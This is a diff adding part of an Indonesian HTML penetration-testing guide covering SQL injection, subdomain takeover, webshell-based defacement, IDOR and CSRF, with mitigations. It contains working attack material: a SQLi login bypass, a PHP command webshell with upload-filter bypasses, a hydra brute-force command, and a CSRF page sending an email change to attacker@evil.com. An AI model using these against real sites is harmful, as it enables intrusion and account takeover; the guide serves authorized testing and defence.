+                                <li>Authentication bypass: <code>' OR '1'='1</code> di login</li>
+                                <li>Data leakage seluruh tabel</li>
+                                <li>Data modification/deletion</li>
+                                <li>Privilege escalation via stored procedure</li>
+                            </ul>
+                        </div>
+                    </div>
+
+                    <div class="uc-step" style="border-color: var(--green);">
+                        <div class="step-head"><span class="step-num">05</span><span class="step-title">Mitigasi &
+                                Verifikasi</span><span class="step-phase"
+                                style="background:var(--green-bg);color:var(--green);">Defend</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Mitigasi Wajib (Developer)</div>
+                            <ul class="ulist">
+                                <li><strong>Prepared Statements / Parameterized Query</strong> — satu-satunya solusi
+                                    tuntas</li>
+                                <li><strong>Stored Procedures</strong> yang ditulis dengan parameterized queries</li>
+                                <li><strong>Input validation:</strong> tipe data, panjang, format (whitelist, bukan
+                                    blacklist)</li>
+                                <li><strong>Principle of Least Privilege:</strong> DB user aplikasi tidak perlu DROP/FILE
+                                    privilege</li>
+                                <li><strong>ORM yang benar:</strong> jangan interpolasi string di query ORM</li>
+                                <li><strong>Error handling:</strong> jangan tampilkan pesan error DB ke user</li>
+                                <li><strong>WAF sebagai defense-in-depth</strong> (ModSecurity, Cloudflare)</li>
+                            </ul>
+                            <div class="slabel">Contoh Fix (PHP)</div>
+                            <div class="codebox">// VULNERABLE
+                                $query = "SELECT * FROM users WHERE id = " . $_GET['id'];
+
+                                // FIXED (Prepared Statement)
+                                $stmt = $pdo->prepare("SELECT * FROM users WHERE id = ?");
+                                $stmt->execute([$_GET['id']]);</div>
+                            <div class="slabel">Verifikasi</div>
+                            <ul class="ulist">
+                                <li>Re-run sqlmap — harus 0 injection point</li>
+                                <li>Manual test semua payload deteksi dari langkah 02</li>
+                                <li>Code review semua query di codebase</li>
+                                <li>Cek query di ORM: tidak ada <code>raw()</code> atau <code>exec()</code> dengan input
+                                    user</li>
+                            </ul>
+                            <div class="slabel">Referensi</div>
+                            <div class="pills"><span class="pill"><a
+                                        href="https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html"
+                                        target="_blank" style="color:inherit">OWASP SQLi Prevention</a></span><span
+                                    class="pill"><a href="https://portswigger.net/web-security/sql-injection"
+                                        target="_blank" style="color:inherit">PortSwigger SQLi Labs</a></span></div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- SUBDOMAIN TAKEOVER -->
+            <div class="uc" id="uc-subdomain">
+                <div style="margin-bottom:1rem;">
+                    <div style="font-size:16px;font-weight:600;margin-bottom:4px;">Use Case 3 — Subdomain Takeover</div>
+                    <div style="font-size:12px;color:var(--text2);">Tujuan: Memastikan tidak ada subdomain yang mengarah
+                        ke layanan pihak ketiga yang sudah tidak aktif, yang bisa diklaim ulang oleh penyerang.</div>
+                </div>
+
+                <div class="uc-flow">
+                    <div class="uc-step">
+                        <div class="step-head"><span class="step-num">01</span><span class="step-title">Enumerasi Seluruh
+                                Subdomain</span><span class="step-phase">Recon</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Metode Pengumpulan</div>
+                            <ul class="ulist">
+                                <li>Certificate Transparency logs: crt.sh, censys.io</li>
+                                <li>DNS brute-force dengan wordlist</li>
+                                <li>ASN-based discovery (semua IP range milik target)</li>
+                                <li>Reverse NS lookup</li>
+                                <li>Google dorking: <code>site:target.com -www</code></li>
+                                <li>Scraping dari GitHub, Shodan, VirusTotal</li>
+                            </ul>
+                            <div class="codebox">subfinder -d target.com -all -silent | tee subdomains.txt
+                                amass enum -passive -d target.com >> subdomains.txt
+                                sort -u subdomains.txt -o subdomains.txt</div>
+                        </div>
+                    </div>
+
+                    <div class="uc-step">
+                        <div class="step-head"><span class="step-num">02</span><span class="step-title">Probing — Cek
+                                Status DNS & HTTP</span><span class="step-phase">Probing</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Yang Dicari</div>
+                            <ul class="ulist">
+                                <li>CNAME yang mengarah ke layanan tidak aktif (dangling CNAME)</li>
+                                <li>HTTP response dengan pesan klaim: "There isn't a GitHub Pages site here",
+                                    "NoSuchBucket", "The specified bucket does not exist"</li>
+                                <li>NS record yang mengarah ke DNS provider yang sudah tidak terdaftar</li>
+                            </ul>
+                            <div class="codebox"># Resolve semua subdomain dan cek HTTP status
+                                httpx -l subdomains.txt -status-code -title -tech-detect -o live.txt
+
+                                # Cek dangling CNAME spesifik
+                                dnsx -l subdomains.txt -cname -silent | tee cnames.txt
+
+                                # Scan otomatis dengan nuclei (template takeover)
+                                nuclei -l live.txt -t takeovers/ -severity medium,high,critical</div>
+                            <div class="slabel">Layanan Rentan yang Umum</div>
+                            <div class="pills"><span class="pill">GitHub Pages</span><span class="pill">AWS S3</span><span
+                                    class="pill">Heroku</span><span class="pill">Netlify</span><span
+                                    class="pill">Vercel</span><span class="pill">Azure App Service</span><span
+                                    class="pill">Fastly</span><span class="pill">Shopify</span></div>
+                        </div>
+                    </div>
+
+                    <div class="uc-step">
+                        <div class="step-head"><span class="step-num">03</span><span class="step-title">Validasi Manual
+                                Dangling CNAME</span><span class="step-phase">Weaponize</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Alur Validasi</div>
+                            <div class="codebox"># 1. Cek CNAME subdomain target
+                                dig staging.target.com CNAME
+                                # Output: staging.target.com → target.github.io
+
+                                # 2. Cek apakah target.github.io diklaim
+                                curl -s https://target.github.io | grep "There isn't a GitHub Pages"
+                                # Jika muncul → VULNERABLE
+
+                                # 3. Cek jika mengarah ke S3
+                                dig assets.target.com CNAME
+                                # Output: assets.target.com → target-assets.s3.amazonaws.com
+                                aws s3 ls s3://target-assets 2>&1 | grep "NoSuchBucket"
+                                # Jika NoSuchBucket → bucket bisa diklaim</div>
+                            <div class="slabel">PoC Etis (Tanpa Eksploitasi Penuh)</div>
+                            <ul class="ulist">
+                                <li>Klaim layanan, upload halaman HTML dengan konten proof (jangan konten berbahaya)</li>
+                                <li>Screenshot subdomain yang sekarang Anda kontrol</li>
+                                <li>Segera hapus setelah screenshot untuk laporan</li>
+                                <li>Catat CNAME chain lengkap sebagai bukti</li>
+                            </ul>
+                        </div>
+                    </div>
+
+                    <div class="uc-step">
+                        <div class="step-head"><span class="step-num">04</span><span class="step-title">Dampak
+                                Nyata</span><span class="step-phase">Escalate</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Skenario Serangan Jika Dieksploitasi</div>
+                            <ul class="ulist">
+                                <li><strong>Cookie theft:</strong> Set cookie di subdomain target → valid untuk parent
+                                    domain jika misconfigured</li>
+                                <li><strong>Phishing halaman login palsu</strong> di subdomain yang terlihat legitimate
+                                </li>
+                                <li><strong>Bypass CORS:</strong> Jika whitelist CORS menyertakan subdomain yang dikuasai
+                                    penyerang</li>
+                                <li><strong>OAuth redirect hijack:</strong> Jika subdomain terdaftar sebagai redirect URI
+                                </li>
+                                <li><strong>Email spoofing:</strong> Jika subdomain digunakan untuk mail records</li>
+                            </ul>
+                            <div class="codebox">Subdomain takeover di auth.target.com
+                                → Penyerang kontrol auth.target.com
+                                → Kirim phishing link ke user (URL terlihat legitimate)
+                                → Inject script untuk steal cookie session
+                                → Bypass CORS whitelist yang allow auth.target.com
+                                → Full account takeover</div>
+                        </div>
+                    </div>
+
+                    <div class="uc-step" style="border-color: var(--green);">
+                        <div class="step-head"><span class="step-num">05</span><span class="step-title">Mitigasi &
+                                Verifikasi</span><span class="step-phase"
+                                style="background:var(--green-bg);color:var(--green);">Defend</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Mitigasi Wajib</div>
+                            <ul class="ulist">
+                                <li><strong>Hapus CNAME record</strong> yang sudah tidak digunakan segera</li>
+                                <li><strong>DNS audit berkala:</strong> review semua record setiap 3 bulan</li>
+                                <li><strong>Monitoring otomatis:</strong> alert jika ada CNAME yang mengarah ke layanan
+                                    tidak aktif</li>
+                                <li><strong>Proses offboarding:</strong> saat menghapus layanan, hapus DNS record secara
+                                    bersamaan</li>
+                                <li><strong>Gunakan CAA record</strong> untuk membatasi CA yang bisa issue sertifikat</li>
+                                <li><strong>Cookie scope:</strong> set cookie dengan <code>Domain=target.com</code> bukan
+                                    <code>.target.com</code> jika tidak perlu subdomain</li>
+                            </ul>
+                            <div class="slabel">Monitoring Tool</div>
+                            <div class="pills"><span class="pill">subjack</span><span class="pill">nuclei takeover
+                                    templates</span><span class="pill">can-i-take-over-xyz (GitHub)</span></div>
+                            <div class="codebox"># Jadwalkan scan berkala di CI/CD
+                                nuclei -l all-subdomains.txt -t takeovers/ -silent | notify</div>
+                            <div class="slabel">Referensi</div>
+                            <div class="pills"><span class="pill"><a
+                                        href="https://github.com/EdOverflow/can-i-take-over-xyz" target="_blank"
+                                        style="color:inherit">can-i-take-over-xyz</a></span><span class="pill"><a
+                                        href="https://owasp.org/www-project-web-security-testing-guide/" target="_blank"
+                                        style="color:inherit">OWASP WSTG</a></span></div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- DEFACEMENT -->
+            <div class="uc" id="uc-deface">
+                <div style="margin-bottom:1rem;">
+                    <div style="font-size:16px;font-weight:600;margin-bottom:4px;">Use Case 4 — Website Defacement</div>
+                    <div style="font-size:12px;color:var(--text2);">Tujuan: Memastikan tidak ada vektor yang memungkinkan
+                        penyerang memodifikasi tampilan atau konten halaman web.</div>
+                </div>
+
+                <div class="note" style="border-color: var(--amber); margin-bottom:1rem;">Defacement bukan serangan
+                    tunggal — ini adalah <strong>hasil akhir</strong> dari kombinasi kerentanan. Mengamankan dari
+                    defacement berarti menutup semua pintu masuk berikut.</div>
+
+                <div class="uc-flow">
+                    <div class="uc-step">
+                        <div class="step-head"><span class="step-num">01</span><span class="step-title">Pemetaan Vektor
+                                Masuk Potensial</span><span class="step-phase">Recon</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Vektor Paling Umum untuk Defacement</div>
+                            <ul class="ulist">
+                                <li><strong>File upload vulnerability</strong> — upload webshell melalui form upload</li>
+                                <li><strong>RCE via SQLi</strong> — INTO OUTFILE atau xp_cmdshell</li>
+                                <li><strong>RCE via SSTI</strong> — template injection yang mencapai OS command</li>
+                                <li><strong>Weak credentials</strong> — brute force CMS admin (WordPress, Joomla)</li>
+                                <li><strong>Outdated CMS/plugin</strong> — CVE yang diketahui publik</li>
+                                <li><strong>Misconfigured server</strong> — directory listing, writeable web root</li>
+                                <li><strong>Supply chain</strong> — CDN atau third-party script yang dikompromikan</li>
+                            </ul>
+                            <div class="codebox"># Deteksi CMS dan versi
+                                whatweb https://target.com
+                                wpscan --url https://target.com --enumerate p,t,u # WordPress
+                                droopescan scan drupal -u https://target.com # Drupal</div>
+                        </div>
+                    </div>
+
+                    <div class="uc-step">
+                        <div class="step-head"><span class="step-num">02</span><span class="step-title">Probing — File
+                                Upload & CMS</span><span class="step-phase">Probing</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Test File Upload</div>
+                            <ul class="ulist">
+                                <li>Upload file PHP dengan extension disamarkan: <code>shell.php.jpg</code>,
+                                    <code>shell.php%00.jpg</code></li>
+                                <li>Ubah Content-Type header ke <code>image/jpeg</code> saat upload .php</li>
+                                <li>Test MIME-type bypass: magic bytes <code>GIF89a</code> + PHP code</li>
+                                <li>Upload .htaccess untuk override file handler</li>
+                                <li>Path traversal di filename: <code>../../../webshell.php</code></li>
+                            </ul>
+                            <div class="slabel">Test CMS Admin</div>
+                            <div class="codebox"># WordPress default path
+                                curl https://target.com/wp-login.php
+
+                                # Brute force (hanya pada authorized pentest)
+                                hydra -L users.txt -P passwords.txt target.com http-post-form \
+                                "/wp-login.php:log=^USER^&pwd=^PASS^:Invalid username"
+
+                                # Cek plugin yang rentan
+                                wpscan --url https://target.com --enumerate vp --api-token TOKEN</div>
+                        </div>
+                    </div>
+
+                    <div class="uc-step">
+                        <div class="step-head"><span class="step-num">03</span><span class="step-title">Eksploitasi —
+                                Webshell Upload PoC</span><span class="step-phase">Weaponize</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Teknik Bypass Upload Filter</div>
+                            <div class="codebox"># 1. Double extension
+                                mv shell.php shell.php.jpg
+
+                                # 2. MIME type spoofing (ubah di Burp)
+                                Content-Type: image/jpeg
+                                # isi file: GIF89a &lt;?php system($_GET['c']); ?&gt;
+
+                                # 3. Null byte injection (PHP < 5.3)
+                                shell.php%00.jpg
+
+                                # 4. Upload .htaccess dulu
+                                AddType application/x-httpd-php .jpg
+                                # Lalu upload shell.jpg yang berisi PHP code
+
+                                # 5. Case sensitivity
+                                shell.pHp, shell.PHP5, shell.phtml, shell.phar</div>
+                            <div class="slabel">Webshell Minimal untuk PoC</div>
+                            <div class="codebox">
+                                &lt;?php echo "FILE_UPLOAD_RCE_PROOF:" . phpversion() . ":" . getcwd(); ?&gt;</div>
+                            <div class="slabel">Test Directory Writable</div>
+                            <div class="codebox">curl -X PUT https://target.com/test.txt -d "test"
+                                # Jika response 201/200 → web root writable</div>
+                        </div>
+                    </div>
+
+                    <div class="uc-step">
+                        <div class="step-head"><span class="step-num">04</span><span class="step-title">Simulasi
+                                Defacement (Tanpa Kerusakan)</span><span class="step-phase">Escalate</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Alur Setelah Webshell Berhasil Upload</div>
+                            <div class="codebox">Webshell berhasil diupload ke /uploads/shell.php
+                                → Akses: https://target.com/uploads/shell.php?c=id
+                                → Output: uid=33(www-data) gid=33(www-data)
+                                → Cek file yang bisa ditulis: find /var/www -writable
+                                → Akses index.html / index.php
+                                → Modifikasi konten (defacement)
+                                → Persistent: tambah backdoor di .htaccess atau cron</div>
+                            <div class="slabel">PoC Etis</div>
+                            <ul class="ulist">
+                                <li>Jangan modifikasi file asli — hanya screenshot output <code>id</code> dan
+                                    <code>pwd</code> sebagai bukti</li>
+                                <li>Hapus webshell segera setelah screenshot</li>
+                                <li>Dokumentasikan path upload dan URL akses</li>
+                            </ul>
+                        </div>
+                    </div>
+
+                    <div class="uc-step" style="border-color: var(--green);">
+                        <div class="step-head"><span class="step-num">05</span><span class="step-title">Mitigasi &
+                                Verifikasi</span><span class="step-phase"
+                                style="background:var(--green-bg);color:var(--green);">Defend</span></div>
+                        <div class="step-body">
+                            <div class="slabel">Mitigasi File Upload</div>
+                            <ul class="ulist">
+                                <li><strong>Validasi MIME type sisi server</strong> — jangan percaya Content-Type dari
+                                    client</li>
+                                <li><strong>Re-encode file:</strong> proses ulang gambar dengan library (ImageMagick, PIL)
+                                    untuk hapus embedded code</li>
+                                <li><strong>Simpan upload di luar web root</strong> — serve melalui script, bukan akses
+                                    langsung</li>
+                                <li><strong>Rename file saat upload</strong> — hapus ekstensi asli dari nama file</li>
+                                <li><strong>Web root read-only:</strong> permission <code>755</code> untuk direktori,
+                                    <code>644</code> untuk file</li>
+                                <li><strong>Nonaktifkan PHP execution</strong> di direktori upload: <code>php_flag engine
+                                        off</code> di .htaccess</li>
+                            </ul>
+                            <div class="slabel">Mitigasi CMS</div>
+                            <ul class="ulist">
+                                <li>Update CMS, plugin, theme ke versi terbaru</li>
+                                <li>Hapus plugin/theme yang tidak digunakan</li>
+                                <li>Aktifkan 2FA untuk akun admin CMS</li>
+                                <li>Ubah URL admin dari default (<code>/wp-admin</code> → custom path)</li>
+                                <li>Rate limiting pada halaman login CMS</li>
+                            </ul>
+                            <div class="slabel">Monitoring Integritas</div>
+                            <div class="pills"><span class="pill">AIDE</span><span class="pill">Tripwire</span><span
+                                    class="pill">inotifywait</span><span class="pill">Cloudflare Page Shield</span></div>
+                            <div class="codebox"># Monitor perubahan file web root
+                                inotifywait -m -r /var/www/html -e modify,create,delete</div>
+                            <div class="slabel">Referensi</div>
+                            <div class="pills"><span class="pill"><a
+                                        href="https://portswigger.net/web-security/file-upload" target="_blank"
+                                        style="color:inherit">PortSwigger: File Upload Labs</a></span><span
+                                    class="pill"><a
+                                        href="https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html"
+                                        target="_blank" style="color:inherit">OWASP File Upload</a></span></div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- BONUS: IDOR & CSRF -->
+            <div class="uc" id="uc-bonus">
+                <div style="margin-bottom:1rem;">
+                    <div style="font-size:16px;font-weight:600;margin-bottom:4px;">Bonus Use Case — IDOR & CSRF</div>
+                    <div style="font-size:12px;color:var(--text2);">Dua kerentanan logic yang sering diabaikan namun
+                        berdampak besar pada kerahasiaan dan integritas data.</div>
+                </div>
+
+                <div class="bonus-grid">
+
+                    <div class="bonus-card">
+                        <div class="bonus-title">IDOR — Insecure Direct Object Reference</div>
+                        <div class="slabel">Identifikasi</div>
+                        <ul class="ulist">
+                            <li>Endpoint dengan ID langsung: <code>/api/orders/1337</code></li>
+                            <li>Parameter yang merujuk resource user lain</li>
+                            <li>ID sequential atau prediktable</li>
+                            <li>JWT claim yang berisi user ID</li>
+                        </ul>
+                        <div class="slabel">PoC Steps</div>
+                        <div class="codebox"># 1. Login sebagai User A, buat resource
+                            POST /api/orders → order_id: 1337
+
+                            # 2. Login sebagai User B, akses resource User A
+                            GET /api/orders/1337
+                            # Jika berhasil → IDOR
+
+                            # Variasi: ubah ID di JWT body
+                            # Variasi: ganti UUID dengan UUID user lain
+                            # Variasi: parameter di POST body: user_id=2</div>
+                        <div class="slabel">Mitigasi</div>
+                        <ul class="ulist">
+                            <li>Validasi kepemilikan resource di setiap request</li>
+                            <li>Gunakan indirect reference (mapping per session)</li>
+                            <li>Authorization check: apakah user ini berhak akses object ini?</li>
+                            <li>Gunakan UUID acak, bukan sequential integer</li>
+                        </ul>
+                    </div>
+
+                    <div class="bonus-card">
+                        <div class="bonus-title">CSRF — Cross-Site Request Forgery</div>
+                        <div class="slabel">Identifikasi</div>
+                        <ul class="ulist">
+                            <li>State-changing action tanpa CSRF token</li>
+                            <li>Aksi penting: ganti email, password, transfer dana</li>
+                            <li>Cookie-based auth tanpa <code>SameSite</code> flag</li>
+                            <li>API yang menerima <code>application/x-www-form-urlencoded</code></li>
+                        </ul>
+                        <div class="slabel">PoC Steps</div>
+                        <div class="codebox">&lt;!-- CSRF PoC Page --&gt;
+                            &lt;html&gt;
+                            &lt;body onload="document.forms[0].submit()"&gt;
+                            &lt;form method="POST" action="https://target.com/change-email"&gt;
+                            &lt;input name="email" value="attacker@evil.com"&gt;
+                            &lt;/form&gt;
+                            &lt;/body&gt;
+                            &lt;/html&gt;
+                            &lt;!-- Jika email berubah ketika korban kunjungi halaman → CSRF --&gt;</div>
+                        <div class="slabel">Mitigasi</div>
+                        <ul class="ulist">
+                            <li>CSRF token: unik per session, validasi di server</li>
+                            <li><code>SameSite=Strict</code> atau <code>SameSite=Lax</code> pada semua cookie</li>
+                            <li>Verifikasi <code>Origin</code> dan <code>Referer</code> header</li>
+                            <li>Double Submit Cookie pattern</li>
+                            <li>Require re-authentication untuk aksi kritis</li>
+                        </ul>
+                    </div>
+                </div>
+
+                <div class="uc-step" style="border-color: var(--green);">
+                    <div class="step-head"><span class="step-num">✓</span><span class="step-title">Security Checklist
+                            Gabungan</span><span class="step-phase"
+                            style="background:var(--green-bg);color:var(--green);">Final Check</span></div>
+                    <div class="step-body">
+                        <div class="slabel">Checklist Sebelum Deployment</div>
+                        <ul class="ulist">
+                            <li>[ ] Semua input di-sanitize dan di-encode sebelum output ke HTML</li>
+                            <li>[ ] CSP header aktif tanpa unsafe-inline</li>
+                            <li>[ ] Semua query menggunakan prepared statement</li>
+                            <li>[ ] DB user aplikasi hanya punya SELECT/INSERT/UPDATE minimum</li>
+                            <li>[ ] DNS audit — tidak ada dangling CNAME</li>
+                            <li>[ ] File upload: tersimpan di luar web root, PHP execution dinonaktifkan</li>
+                            <li>[ ] CMS dan semua plugin up-to-date</li>
+                            <li>[ ] CSRF token pada semua form state-changing</li>
+                            <li>[ ] SameSite cookie flag terpasang</li>
+                            <li>[ ] Authorization check pada setiap endpoint (bukan hanya authentication)</li>
+                            <li>[ ] Security headers lengkap: HSTS, X-Frame-Options, X-Content-Type-Options</li>
+                            <li>[ ] Error messages tidak bocorkan stack trace ke user</li>
+                            <li>[ ] Rate limiting pada login, signup, API endpoint sensitif</li>
+                            <li>[ ] Monitoring integritas file web root aktif</li>
+                        </ul>
+                    </div>
+                </div>
+            </div>
+
+        </div><!-- end phase usecases -->
+    </div><!-- end container -->
+
+    <script>
+        function show(id, el) {
+            document.querySelectorAll('.phase').forEach(p => p.classList.remove('active'));
+            document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
+            const phaseEl = document.getElementById('phase-' + id);
+            if (phaseEl) {
+                phaseEl.classList.add('active');
+            }
+            if (el) {
+                el.classList.add('active');
+            }
+        }
+
+        function showUC(id, el) {
+            document.querySelectorAll('.uc').forEach(u => u.classList.remove('active'));
+            document.querySelectorAll('#uc-tabs .tab').forEach(t => t.classList.remove('active'));
+            const ucEl = document.getElementById('uc-' + id);
+            if (ucEl) {
+                ucEl.classList.add('active');
+            }
+            if (el) {
+                el.classList.add('active');
+            }
+        }
+
+        function toggle(el) {
+            el.classList.toggle('open');
+        }
+    </script>
+</body>
+</html>
